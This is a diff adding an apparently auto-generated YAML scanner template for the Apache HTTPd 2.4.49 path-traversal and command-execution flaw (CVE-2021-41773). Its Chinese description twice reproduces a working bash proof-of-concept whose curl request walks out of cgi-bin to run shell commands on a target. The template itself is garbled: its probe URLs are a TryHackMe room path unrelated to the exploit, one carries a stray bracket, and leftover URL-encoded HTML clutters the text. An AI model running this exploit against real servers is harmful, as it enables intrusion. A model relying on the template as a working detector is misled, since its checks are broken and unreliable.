@@ -1,0 +1,156 @@
+Id:
+VulnIde: 'vuln-Tss-6355'
+Name: 'Apache HTTPd 2.4.49 路径穿越与命令执行漏洞（CVE-2021-41773）'
+CVEId: 'CVE-2021-41773'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/room/ohmyweb）'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/room/ohmyweb'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Apache HTTPd 2.4.49 路径穿越与命令执行漏洞（CVE-2021-41773）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EUTE-2021-41773%3C/h1%3E
+  %3Cp%3EUTE-2021-41773的小收件箱%3C/p%3E
+  %3Ch3%3E用途%3C/h3%3E
+  %3Cp%3E1.在脚本中设定目标%3Cbr%3E
+  2.运行%3C/p%3E
+  %3Ch3%3E引用%3C/h3%3E
+  %3Cp%3E[Exploit on ExploitDB]（https://www.exploit-db.com/exploits/50383）%3Cbr%3E
+  [THM房间]（https://tryhackme.com/room/ohmyweb）%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  # Exploit Title: Apache HTTP Server 2.4.49 - Path Traversal & Remote Code Execution (RCE)
+  # Date: 12.03.22
+  # Exploit Author: the29a (0x29a.in)
+  # Vendor Homepage: https://apache.org/
+  # Version: 2.4.49
+  # Tested on: 2.4.49
+  # CVE: CVE-2021-41773
+  #!/bin/bash
+  TARGET='10.10.104.94' # Set host
+  PATH="/bin/bash"
+  COMMAND="whoami && pwd && id"
+  /usr/bin/curl "$TARGET/cgi-bin/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e$PATH" -d "echo Content-Type: text/plain; echo; $COMMAND" -H "Content-Type: text/plain"
+  # CVE-2021-41773
+  Small PoC of CVE-2021-41773
+  ## Usage  
+  1. Set target in script
+  2. Run
+  ## Reference
+  [Exploit on ExploitDB](https://www.exploit-db.com/exploits/50383)  
+  [THM Room](https://tryhackme.com/room/ohmyweb)
+  #UTE-2021-41773
+  UTE-2021-41773的小收件箱
+  ##用途  
+  1.在脚本中设定目标
+  2.运行
+  ##引用
+  [Exploit on ExploitDB]（https://www.exploit-db.com/exploits/50383）  
+  [THM房间]（https://tryhackme.com/room/ohmyweb）
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-12642）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=112642
+  https://github.com/the29a/CVE-2021-41773
+  https://www.exploit-db.com/exploits/50383）%3Cbr%3E
+  https://apache.org/
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache HTTPd 2.4.49 路径穿越与命令执行漏洞（CVE-2021-41773）
+    Description: |
+      【语料描述】Apache HTTPd 2.4.49 路径穿越与命令执行漏洞（CVE-2021-41773）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EUTE-2021-41773%3C/h1%3E
+      %3Cp%3EUTE-2021-41773的小收件箱%3C/p%3E
+      %3Ch3%3E用途%3C/h3%3E
+      %3Cp%3E1.在脚本中设定目标%3Cbr%3E
+      2.运行%3C/p%3E
+      %3Ch3%3E引用%3C/h3%3E
+      %3Cp%3E[Exploit on ExploitDB]（https://www.exploit-db.com/exploits/50383）%3Cbr%3E
+      [THM房间]（https://tryhackme.com/room/ohmyweb）%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      # Exploit Title: Apache HTTP Server 2.4.49 - Path Traversal & Remote Code Execution (RCE)
+      # Date: 12.03.22
+      # Exploit Author: the29a (0x29a.in)
+      # Vendor Homepage: https://apache.org/
+      # Version: 2.4.49
+      # Tested on: 2.4.49
+      # CVE: CVE-2021-41773
+      #!/bin/bash
+      TARGET='10.10.104.94' # Set host
+      PATH="/bin/bash"
+      COMMAND="whoami && pwd && id"
+      /usr/bin/curl "$TARGET/cgi-bin/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e$PATH" -d "echo Content-Type: text/plain; echo; $COMMAND" -H "Content-Type: text/plain"
+      # CVE-2021-41773
+      Small PoC of CVE-2021-41773
+      ## Usage  
+      1. Set target in script
+      2. Run
+      ## Reference
+      [Exploit on ExploitDB](https://www.exploit-db.com/exploits/50383)  
+      [THM Room](https://tryhackme.com/room/ohmyweb)
+      #UTE-2021-41773
+      UTE-2021-41773的小收件箱
+      ##用途  
+      1.在脚本中设定目标
+      2.运行
+      ##引用
+      [Exploit on ExploitDB]（https://www.exploit-db.com/exploits/50383）  
+      [THM房间]（https://tryhackme.com/room/ohmyweb）
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-12642）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-12642)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-12642). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
